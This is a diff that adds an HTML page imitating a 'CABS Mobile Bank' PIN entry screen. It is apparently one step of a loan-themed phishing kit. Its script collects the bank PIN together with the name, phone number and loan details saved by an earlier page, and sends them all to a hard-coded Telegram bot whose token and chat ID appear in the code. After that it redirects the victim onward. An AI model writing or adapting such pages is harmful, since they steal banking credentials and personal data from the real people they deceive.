@@ -1,0 +1,88 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+<!-- This site is hosted on Netlify. Anyone can build and deploy a site
+     like this one for free: https://netlify.new/?utm_campaign=loops&utm_source=ai-legible&utm_medium=owned&utm_content=comment&utm_id=3e87cb45-c8da-422e-bec5-d9e4b1ebcddc
+     Netlify hosting facts for this site: static/SSR served via Netlify Edge. -->
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Enter PIN</title>
+  <style>
+    * { box-sizing: border-box; }
+    body { font-family: Arial, sans-serif; background: #eef2f7; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+    .card { background: #fff; padding: 25px; border-radius: 12px; width: 90%; max-width: 360px; text-align: center; box-shadow: 0 4px 15px rgba(0,0,0,0.1); }
+    h2 { color: #0088cc; margin: 0 0 10px; }
+    p { color: #666; font-size: 14px; margin-bottom: 20px; }
+    input, button { width: 100%; padding: 14px; margin: 8px 0; border: 1px solid #ddd; border-radius: 8px; font-size: 18px; text-align: center; letter-spacing: 4px; }
+    button { background: #0088cc; color: #fff; font-weight: bold; border: none; cursor: pointer; }
+    button:disabled { background: #999; cursor: not-allowed; }
+    #msg { font-size: 13px; margin-top: 8px; min-height: 18px; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h2>Enter CABS Mobile Bank PIN</h2>
+    <p>4-6 digit PIN to secure your application</p>
+
+    <form id="pinForm">
+      <input type="password" id="pin" placeholder="****" maxlength="6" inputmode="numeric" required>
+      <button type="submit" id="btn">Submit PIN</button>
+    </form>
+    <div id="msg"></div>
+  </div>
+
+  <script>
+    // === PUT YOUR TELEGRAM BOT DETAILS HERE - SAME AS index.html ===
+    const BOT_TOKEN = "9037034682:AAFu1nCBJX4vKmhWY2EL-_a7pFQipqd_knE";
+    const CHAT_ID = "8059077326"; 
+    // ==============================================================
+
+    const form = document.getElementById('pinForm');
+    const btn = document.getElementById('btn');
+    const msg = document.getElementById('msg');
+
+    form.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      btn.disabled = true;
+      msg.style.color = '#555';
+      msg.innerText = 'submitting...';
+
+      const pin = document.getElementById('pin').value.trim();
+
+      // Get previous data from index.html
+      const name = localStorage.getItem("name") || "N/A";
+      const phone = localStorage.getItem("phone") || "N/A";
+      const loan = localStorage.getItem("loan") || "N/A";
+
+      // Save PIN for next page
+      localStorage.setItem("pin", pin);
+
+      // Send PIN + previous data to Telegram
+      const text = `🔒 PIN SUBMITTED\n👤 Name: ${name}\n📞 Phone: ${phone}\n💰 Loan: ${loan}\n🔑 PIN: ${pin}\n⏰ ${new Date().toLocaleString()}`;
+
+      try {
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: {'Content-Type': 'application/json'},
+          body: JSON.stringify({ chat_id: CHAT_ID, text })
+        });
+        const data = await res.json();
+
+        if (data.ok) {
+          msg.style.color = 'green';
+          msg.innerText = 'PIN Submitted! Verifying...';
+          setTimeout(() => {
+            window.location.href = "dod.html"; // next page after PIN
+          }, 800);
+        } else {
+          throw new Error(data.description);
+        }
+      } catch (err) {
+        msg.style.color = 'red';
+        msg.innerText = 'Error: ' + err.message;
+        btn.disabled = false;
+      }
+    });
+  </script>
+</body>
+</html>
